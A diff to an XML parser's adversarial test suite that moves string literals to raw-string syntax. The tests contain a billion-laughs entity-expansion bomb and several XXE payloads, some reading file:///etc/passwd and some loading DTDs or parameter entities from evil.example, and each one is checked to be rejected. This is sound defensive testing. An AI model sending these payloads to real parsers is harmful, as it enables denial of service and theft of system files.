@@ -10,7 +10,7 @@ fun BuildElementWithAttrs(count: I64) -> String {
 	for i < count {
 		sb.Append(" a")
 		sb.AppendI64(i)
-		sb.Append("=\"v\"")
+		sb.Append(#"="v""#)
 		i += 1
 	}
 	sb.Append("/>")
@@ -19,13 +19,13 @@ fun BuildElementWithAttrs(count: I64) -> String {
 
 fun BuildBillionLaughs() -> String {
 	let sb = StringBuilder.New()
-	sb.Append("<?xml version=\"1.0\"?><!DOCTYPE lolz [")
-	sb.Append("<!ENTITY lol \"lol\">")
-	sb.Append("<!ENTITY lol1 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\">")
-	sb.Append("<!ENTITY lol2 \"&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;\">")
-	sb.Append("<!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">")
-	sb.Append("<!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">")
-	sb.Append("<!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">")
+	sb.Append(#"<?xml version="1.0"?><!DOCTYPE lolz ["#)
+	sb.Append(#"<!ENTITY lol "lol">"#)
+	sb.Append(#"<!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">"#)
+	sb.Append(#"<!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">"#)
+	sb.Append(#"<!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">"#)
+	sb.Append(#"<!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">"#)
+	sb.Append(#"<!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;">"#)
 	sb.Append("]><lolz>&lol5;</lolz>")
 	sb.Build()
 }
@@ -71,20 +71,20 @@ fun TestAdversarialEntityBombsAndXXE(t: ^testing.Test) {
 	ExpectXmlErr(t, XmlDoc.Parse(laughs), .UnsupportedEntity, "billion laughs XmlDoc.Parse")
 
 	// External entity (XXE) variants, including file:// and http:// system identifiers.
-	let xxe1 = "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>"
+	let xxe1 = #"<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>"#
 	ExpectXmlErr(t, Parse(xxe1), .UnsupportedEntity, "XXE file entity")
-	let xxe2 = "<!DOCTYPE foo SYSTEM \"http://evil.example/xxe.dtd\"><foo/>"
+	let xxe2 = #"<!DOCTYPE foo SYSTEM "http://evil.example/xxe.dtd"><foo/>"#
 	ExpectXmlErr(t, Parse(xxe2), .UnsupportedEntity, "XXE external DTD")
-	let xxe3 = "<!DOCTYPE foo PUBLIC \"-//W3C//DTD XHTML 1.0//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1.dtd\"><foo/>"
+	let xxe3 = #"<!DOCTYPE foo PUBLIC "-//W3C//DTD XHTML 1.0//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1.dtd"><foo/>"#
 	ExpectXmlErr(t, Parse(xxe3), .UnsupportedEntity, "XXE public DTD")
-	let xxe4 = "<!ENTITY xxe SYSTEM \"file:///etc/passwd\"><foo>&xxe;</foo>"
+	let xxe4 = #"<!ENTITY xxe SYSTEM "file:///etc/passwd"><foo>&xxe;</foo>"#
 	ExpectXmlErr(t, Parse(xxe4), .UnsupportedEntity, "direct ENTITY declaration")
-	let xxe5 = "<!DOCTYPE foo [<!ENTITY % pe SYSTEM \"http://evil.example/pe\">%pe;]><foo/>"
+	let xxe5 = #"<!DOCTYPE foo [<!ENTITY % pe SYSTEM "http://evil.example/pe">%pe;]><foo/>"#
 	ExpectXmlErr(t, Parse(xxe5), .UnsupportedEntity, "parameter entity DTD")
 
 	// Non-predefined named entities are rejected even without a DOCTYPE.
 	ExpectXmlErr(t, Parse("<foo>&xxe;</foo>"), .UnsupportedEntity, "named entity without DTD")
-	ExpectXmlErr(t, Parse("<foo a=\"&xxe;\"/>"), .UnsupportedEntity, "named entity in attribute")
+	ExpectXmlErr(t, Parse(#"<foo a="&xxe;"/>"#), .UnsupportedEntity, "named entity in attribute")
 	ExpectXmlErr(t, Parse("<foo>&nbsp;</foo>"), .UnsupportedEntity, "HTML entity rejected")
 	ExpectXmlErr(t, Parse("<foo>&foo-bar;</foo>"), .UnsupportedEntity, "unknown named entity")
 
@@ -117,10 +117,10 @@ fun TestAdversarialAttributeAndByteLimits(t: ^testing.Test) {
 
 	// Custom maxAttributes boundaries pass/fail on both sides.
 	let lim2 = XmlLimits.New(16, 2, 4096)
-	_ = t.AssertOk(ParseWith("<r a=\"1\" b=\"2\"/>", lim2))
-	ExpectXmlErr(t, ParseWith("<r a=\"1\" b=\"2\" c=\"3\"/>", lim2), .LimitExceeded, "3 attrs with maxAttributes=2")
+	_ = t.AssertOk(ParseWith(#"<r a="1" b="2"/>"#, lim2))
+	ExpectXmlErr(t, ParseWith(#"<r a="1" b="2" c="3"/>"#, lim2), .LimitExceeded, "3 attrs with maxAttributes=2")
 	_ = t.AssertOk(ParseWith("<r/>", XmlLimits.New(16, 0, 4096)))
-	ExpectXmlErr(t, ParseWith("<r a=\"1\"/>", XmlLimits.New(16, 0, 4096)), .LimitExceeded, "attr with maxAttributes=0")
+	ExpectXmlErr(t, ParseWith(#"<r a="1"/>"#, XmlLimits.New(16, 0, 4096)), .LimitExceeded, "attr with maxAttributes=0")
 
 	// maxBytes boundary: exact length passes, one byte over fails.
 	let small = "<r>" + "a".Repeat(95) + "</r>"
